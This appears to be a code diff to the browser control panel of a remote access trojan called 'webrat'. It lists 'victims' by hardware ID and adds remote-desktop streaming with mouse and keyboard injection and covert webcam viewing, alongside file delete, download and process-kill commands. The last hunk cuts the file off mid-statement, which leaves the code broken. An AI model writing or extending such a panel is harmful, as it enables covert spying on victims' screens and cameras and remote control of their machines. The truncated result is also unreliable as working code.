@@ -1,8 +1,6 @@
 (() => {
   const API_KEY = 'webrat-secret-key-2026';
   const container = document.getElementById('tableContainer');
-  const menuMain = document.getElementById('menuMain');
-  const menuClient = document.getElementById('menuClient');
 
   let currentTab = 'webrat';
   let currentClientHwid = null;
@@ -23,6 +21,7 @@
   let fmTimeout = null;
   let offlineMisses = 0;
 
+  // --- WebSocket ---
   function connectWS() {
     const proto = location.protocol === 'https:' ? 'wss://' : 'ws://';
     ws = new WebSocket(proto + location.host);
@@ -104,19 +103,18 @@
     const el = document.getElementById('fpsLabel'); if (el) el.textContent = '0 fps';
   }
 
-  document.querySelectorAll('#menuMain .lefe-item-wrapper, .bottom-account-wrapper').forEach(item => {
-    item.addEventListener('click', () => {
-      const tab = item.dataset.tab; if (!tab) return;
-      setActiveMain(item); switchTab(tab);
-    });
-  });
-  menuClient.querySelectorAll('.lefe-item-wrapper').forEach(item => {
-    item.addEventListener('click', () => {
+  // --- Делегирование событий левой панели ---
+  document.addEventListener('click', (e) => {
+    const item = e.target.closest('.lefe-item-wrapper');
+    if (!item) return;
+    if (item.dataset.tab) {
+      setActiveMain(item); switchTab(item.dataset.tab);
+    } else if (item.dataset.clientAction) {
       const action = item.dataset.clientAction;
-      menuClient.querySelectorAll('.lefe-item-wrapper').forEach(x => x.classList.remove('active'));
+      document.querySelectorAll('#menuClient .lefe-item-wrapper').forEach(x => x.classList.remove('active'));
       item.classList.add('active');
       if (action === 'back') backToMain(); else renderClientSection(action);
-    });
+    }
   });
 
   function setActiveMain(el) {
@@ -192,15 +190,22 @@
 
   async function openClientMenu(hwid) {
     currentClientHwid = hwid; stopVictimsPoll(); offlineMisses = 0;
-    menuMain.style.display = 'none'; menuClient.style.display = 'flex';
-    menuClient.style.flexDirection = 'column'; menuClient.style.gap = '2px';
-    menuClient.querySelectorAll('.lefe-item-wrapper').forEach(x => x.classList.remove('active'));
-    menuClient.querySelector('[data-client-action="back"]').classList.add('active');
+    const menuMain = document.getElementById('menuMain');
+    const menuClient = document.getElementById('menuClient');
+    if (menuMain) menuMain.style.display = 'none';
+    if (menuClient) {
+      menuClient.style.display = 'flex';
+      menuClient.style.flexDirection = 'column';
+      menuClient.style.gap = '2px';
+      menuClient.querySelectorAll('.lefe-item-wrapper').forEach(x => x.classList.remove('active'));
+      const backBtn = menuClient.querySelector('[data-client-action="back"]');
+      if (backBtn) backBtn.classList.add('active');
+    }
     sendWS({ type: 'watch', hwid });
     try {
       const r = await fetch('/api/victims'); const list = await r.json();
       const c = list.find(x => x.hwid === hwid);
-      if (c && c.devices) currentDevices = c.devices;
+      if (c && c.devices) currentDevices = c.devices || { monitors: [], cameras: [] };
     } catch {}
     container.innerHTML = `<div class="page-placeholder"><h1>${hwid}</h1><div class="desc">Select an action</div></div>`;
 
@@ -225,8 +230,10 @@
     stopStreamOnServer(); sendWS({ type: 'unwatch' });
     currentClientHwid = null;
     if (procsTimer) { clearInterval(procsTimer); procsTimer = null; }
-    menuClient.style.display = 'none'; menuMain.style.display = 'flex';
-    menuMain.style.flexDirection = 'column'; menuMain.style.gap = '2px';
+    const menuMain = document.getElementById('menuMain');
+    const menuClient = document.getElementById('menuClient');
+    if (menuClient) menuClient.style.display = 'none';
+    if (menuMain) { menuMain.style.display = 'flex'; menuMain.style.flexDirection = 'column'; menuMain.style.gap = '2px'; }
     switchTab('userlist');
   }
 
@@ -236,9 +243,119 @@
     if (fmTimeout) { clearTimeout(fmTimeout); fmTimeout = null; }
     stopStreamOnServer();
 
-    if (action === 'remote') { /* ...полный блок remote... */ }
-    else if (action === 'webcam') { /* ...полный блок webcam... */ }
-    else if (action === 'processes') {
+    if (action === 'remote') {
+      const monitors = currentDevices.monitors || [];
+      const opts = monitors.length
+        ? monitors.map(m => `<option value="${m.id}">Monitor ${m.id} (${m.width}x${m.height})</option>`).join('')
+        : `<option value="0">Primary monitor</option>`;
+      container.innerHTML = `
+        <div class="command-panel">
+          <h2>Remote desktop</h2>
+          <div class="subtitle">Client: ${currentClientHwid}</div>
+          <div class="toolbar-row">
+            <select id="monitorSelect">${opts}</select>
+            <label class="switch"><input type="checkbox" id="remoteToggle"><span class="slider"></span></label>
+            <span class="switch-label">Stream</span>
+            <span class="fps-label" id="fpsLabel">0 fps</span>
+            <label class="switch"><input type="checkbox" id="mouseToggle"><span class="slider"></span></label>
+            <span class="switch-label">Mouse</span>
+            <label class="switch"><input type="checkbox" id="keyboardToggle"><span class="slider"></span></label>
+            <span class="switch-label">Keyboard</span>
+          </div>
+          <div class="stream-wrap" id="remoteWrap">
+            <span class="stream-empty" id="remoteEmpty">Stream is off</span>
+            <img id="remoteImg" style="display:none;">
+          </div>
+        </div>`;
+      const toggle = document.getElementById('remoteToggle');
+      const select = document.getElementById('monitorSelect');
+      const img = document.getElementById('remoteImg');
+      const mouseToggle = document.getElementById('mouseToggle');
+      const keyboardToggle = document.getElementById('keyboardToggle');
+      toggle.checked = false; mouseToggle.checked = false; keyboardToggle.checked = false;
+      mouseEnabled = false; keyboardEnabled = false;
+
+      toggle.addEventListener('change', () => {
+        const empty = document.getElementById('remoteEmpty');
+        if (toggle.checked) {
+          activeStream = 'remote'; activeStreamId++;
+          empty.style.display = 'none'; img.style.display = 'block'; img.src = '';
+          sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'remote', device: select.value }), streamId: activeStreamId });
+          startFpsCounter();
+        } else { stopStreamOnServer(); empty.style.display = 'block'; }
+      });
+      mouseToggle.addEventListener('change', () => { mouseEnabled = mouseToggle.checked; });
+      keyboardToggle.addEventListener('change', () => { keyboardEnabled = keyboardToggle.checked; });
+
+      img.addEventListener('click', (e) => {
+        if (!mouseEnabled) return;
+        const rect = img.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * img.naturalWidth / rect.width);
+        const y = Math.round((e.clientY - rect.top) * img.naturalHeight / rect.height);
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'click', x, y, button: 'left' }) });
+      });
+      img.addEventListener('dblclick', (e) => {
+        if (!mouseEnabled) return;
+        const rect = img.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * img.naturalWidth / rect.width);
+        const y = Math.round((e.clientY - rect.top) * img.naturalHeight / rect.height);
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'dblclick', x, y, button: 'left' }) });
+      });
+      img.addEventListener('contextmenu', (e) => {
+        e.preventDefault();
+        if (!mouseEnabled) return;
+        const rect = img.getBoundingClientRect();
+        const x = Math.round((e.clientX - rect.left) * img.naturalWidth / rect.width);
+        const y = Math.round((e.clientY - rect.top) * img.naturalHeight / rect.height);
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'click', x, y, button: 'right' }) });
+      });
+      img.addEventListener('wheel', (e) => {
+        e.preventDefault();
+        if (!mouseEnabled) return;
+        sendWS({ type: 'command', id: 'mouse-' + Date.now(), hwid: currentClientHwid, cmd: 'mouse', payload: JSON.stringify({ type: 'wheel', delta: e.deltaY > 0 ? -1 : 1 }) });
+      }, { passive: false });
+
+      document.addEventListener('keydown', keyHandler);
+      function keyHandler(e) {
+        if (!keyboardEnabled) return;
+        if (currentTab !== 'userlist' || activeStream !== 'remote') return;
+        if (e.repeat) return;
+        sendWS({ type: 'command', id: 'key-' + Date.now(), hwid: currentClientHwid, cmd: 'keyboard', payload: JSON.stringify({ type: 'key', code: e.keyCode, down: true }) });
+      }
+    } else if (action === 'webcam') {
+      const cams = currentDevices.cameras || [];
+      const opts = cams.length
+        ? cams.map((c, i) => `<option value="${i}">${c.name || ('Camera ' + i)}</option>`).join('')
+        : `<option value="" disabled>No cameras</option>`;
+      container.innerHTML = `
+        <div class="command-panel">
+          <h2>Webcam</h2>
+          <div class="subtitle">Client: ${currentClientHwid}</div>
+          <div class="toolbar-row">
+            <select id="cameraSelect">${opts}</select>
+            <label class="switch"><input type="checkbox" id="webcamToggle" ${cams.length ? '' : 'disabled'}><span class="slider"></span></label>
+            <span class="switch-label">Stream</span>
+            <span class="fps-label" id="fpsLabel">0 fps</span>
+          </div>
+          <div class="stream-wrap" id="webcamWrap">
+            <span class="stream-empty" id="webcamEmpty">${cams.length ? 'Stream is off' : 'No camera detected'}</span>
+            <img id="webcamImg" style="display:none;">
+          </div>
+        </div>`;
+      const toggle = document.getElementById('webcamToggle');
+      const select = document.getElementById('cameraSelect');
+      const img = document.getElementById('webcamImg');
+      toggle.checked = false;
+      toggle.addEventListener('change', () => {
+        const empty = document.getElementById('webcamEmpty');
+        if (toggle.checked) {
+          activeStream = 'webcam'; activeStreamId++;
+          empty.style.display = 'none'; img.style.display = 'block'; img.src = '';
+          sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'webcam', device: select.value }), streamId: activeStreamId });
+          startFpsCounter();
+        } else { stopStreamOnServer(); empty.style.display = 'block'; }
+      });
+    } else if (action === 'processes') {
       container.innerHTML = `
         <div class="command-panel" style="height:100%;">
           <h2>Processes</h2>
@@ -376,43 +493,4 @@
       const act = d.dataset.act;
       if (act === 'delete') {
         if (confirm('Delete ' + name + '?')) sendWS({ type: 'command', id: 'fm-' + Date.now(), hwid: currentClientHwid, cmd: 'files_delete', payload: full });
-      } else if (act === 'rename') {
-        const newName = prompt('New name:', name);
-        if (newName) sendWS({ type: 'command', id: 'fm-' + Date.now(), hwid: currentClientHwid, cmd: 'files_rename', payload: JSON.stringify({ from: full, to: cur + '\\' + newName }) });
-      } else if (act === 'download') {
-        sendWS({ type: 'command', id: 'fm-' + Date.now(), hwid: currentClientHwid, cmd: 'files_download', payload: full });
-      }
-      closeCtx();
-    }));
-    setTimeout(() => document.addEventListener('click', closeCtx, { once: true }), 50);
-  }
-
-  function openProcContext(x, y, pid, path) {
-    closeCtx();
-    fmCtx = document.createElement('div');
-    fmCtx.className = 'fm-context';
-    fmCtx.style.left = x + 'px'; fmCtx.style.top = y + 'px';
-    fmCtx.innerHTML = `<div data-act="kill">Kill process</div><div data-act="copy">Copy PID</div><div data-act="openloc">Open File location</div>`;
-    document.body.appendChild(fmCtx);
-    fmCtx.querySelectorAll('div').forEach(d => d.addEventListener('click', () => {
-      const act = d.dataset.act;
-      if (act === 'kill') sendWS({ type: 'command', id: 'kill-' + Date.now(), hwid: currentClientHwid, cmd: 'kill_process', payload: pid });
-      else if (act === 'copy') navigator.clipboard?.writeText(pid);
-      else if (act === 'openloc') {
-        if (path) {
-          const dir = path.replace(/[^\\]+$/, '');
-          menuClient.querySelector('[data-client-action="files"]').click();
-          setTimeout(() => {
-            const inp = document.getElementById('fmPath'); if (inp) inp.value = dir;
-            listDir(dir);
-          }, 200);
-        } else showToast('Path unknown');
-      }
-      closeCtx();
-    }));
-    setTimeout(() => document.addEventListener('click', closeCtx, { once: true }), 50);
-  }
-  function closeCtx() { if (fmCtx) { fmCtx.remove(); fmCtx = null; } }
-
-  switchTab('webrat');
-})();
+      } else if (
